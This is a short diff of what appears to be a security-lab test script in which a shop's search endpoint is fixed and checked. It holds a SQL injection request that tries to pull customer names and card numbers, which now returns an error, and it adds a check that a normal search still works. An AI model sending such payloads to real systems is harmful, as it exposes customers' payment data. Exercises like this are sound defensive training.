@@ -10,6 +10,8 @@ nano nano /srv/shop/shop.py | /srv/shop/shop.py
 > exit
 > curl -G http://server/search --data-urlencode "q=x' UNION SELECT name, card FROM customers --"
 ! 4000
+> curl -G http://server/search --data-urlencode "q=tea"
+< Green tea
 > exit
 > ./lab.sh check
 < Solved
